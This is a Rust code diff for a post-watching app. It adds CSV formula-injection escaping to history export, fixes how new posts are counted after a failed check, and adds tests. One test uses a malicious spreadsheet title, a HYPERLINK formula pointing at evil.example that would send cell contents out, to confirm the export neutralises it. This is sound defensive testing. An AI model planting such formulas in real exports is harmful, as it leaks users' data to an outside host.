@@ -97,7 +97,11 @@ impl HistoryEntry {
 
 /// Rows for a CSV export of the history.
 pub fn history_to_csv(entries: &[HistoryEntry]) -> String {
-    let escape = |v: String| {
+    let escape = |mut v: String| {
+        // (A spreadsheet would work out a title that begins like a formula.)
+        if v.starts_with(['=', '+', '-', '@', '\t', '\r']) {
+            v.insert(0, '\'');
+        }
         if v.contains([',', '"', '\n', '\r']) {
             format!("\"{}\"", v.replace('"', "\"\""))
         } else {
@@ -303,10 +307,17 @@ impl WatchEntry {
             let last = page.iter().rposition(|p| {
                 self.seen_ids.contains(&p.id) || self.new_posts.iter().any(|n| n.id == p.id)
             });
-            let since = self.last_checked_at.unwrap_or(0);
+            // (A failed check says nothing of what came before it.)
+            let checked = match self.error {
+                None => self.last_checked_at.unwrap_or(0),
+                Some(_) => 0,
+            };
+            // By the site's own clock, up to where all was looked through.
+            let looked = parse_date(self.updated_seen.as_deref());
+            let since = looked.map_or(checked, |at| checked.min(at.timestamp_millis()));
             let old = |p: &Post| {
                 let added = parse_date(p.added.as_deref());
-                added.is_none_or(|at| at.timestamp_millis() < since)
+                added.is_none_or(|at| at.timestamp_millis() <= since)
             };
             let after = last.map_or(page.len(), |at| at + 1);
             let slid = page[after..].iter().filter(|p| old(p));
@@ -528,6 +539,14 @@ mod tests {
         let mut next = page(2);
         next[49].added = Some("1970-01-01T01:00:00".into());
         assert_eq!(w.apply_check(&next, 9_000_000).len(), 1);
+        // A check that failed in between hides none that came before it.
+        let mut w = WatchEntry::new("s", "1", None, "C", 0);
+        w.apply_check(&page(0), 1_000_000);
+        w.last_checked_at = Some(9_000_000);
+        w.error = Some("offline".into());
+        let mut next = page(1);
+        next[49].added = Some("1970-01-01T01:00:00".into());
+        assert_eq!(w.apply_check(&next, 9_500_000).len(), 1);
         // With no post in common, all of them are.
         let mut far = WatchEntry::new("s", "1", None, "C", 0);
         far.apply_check(&posts(&["x"]), 1);
@@ -589,5 +608,15 @@ mod tests {
             Favorite::creator("s", "1", "C", 0).url(),
             "https://pawchive.pw/s/user/1"
         );
+    }
+
+    #[test]
+    fn a_table_of_the_history_holds_no_formulas() {
+        let mut entry = HistoryEntry::sample("a", 1);
+        entry.title = "=HYPERLINK(\"http://evil.example/?\"&A1,\"open\")".into();
+        let csv = history_to_csv(&[entry]);
+        let row = csv.split("\r\n").nth(1).unwrap();
+        let title = row.split_once(',').unwrap().1;
+        assert!(!title.trim_start_matches('"').starts_with('='), "{row}");
     }
 }
